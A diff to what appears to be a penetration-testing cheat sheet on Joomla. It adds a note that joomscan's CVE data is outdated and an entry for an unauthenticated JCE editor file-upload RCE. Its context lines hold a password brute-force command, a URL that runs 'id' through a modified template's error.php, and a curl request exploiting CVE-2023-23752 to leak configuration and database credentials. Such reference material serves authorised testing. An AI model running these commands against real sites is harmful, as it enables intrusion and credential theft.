@@ -162,6 +162,8 @@ python3 joomla-brute.py -u http://target.com -w /usr/share/wordlists/rockyou.txt
 4. Preview: `http://target.com/templates/<template>/error.php?dcfdd5e021a869fcc6dfaef8bf31377e=id`
 
 **CVEs:**
+- ⚠ joomscan's "core is not vulnerable" is unreliable: its CVE data stops at 2017. Look up the version yourself → [[Tools/Web/joomscan#Version → CVE workflow|joomscan]]
+- CVE-2026-48907 — **JCE editor** ≤ 2.9.99.4: unauthenticated profile import → PHP upload → RCE (MSF `exploit/multi/http/joomla_com_jce_unauth_file_upload_rce`)
 - CVE-2023-23752 — Unauthenticated information disclosure (config data including DB creds) — Joomla 4.0.0–4.2.7
   ```bash
   curl 'http://target.com/api/index.php/v1/config/application?public=true'
@@ -1598,5 +1600,5 @@ curl -sk -X POST 'https://target.com:17778/SolarWinds/InformationService/v3/Json
 ---
 
 *Created: 2026-03-20*
-*Updated: 2026-10-07*
+*Updated: 2026-12-22*
 *Model: claude-opus-5-5*
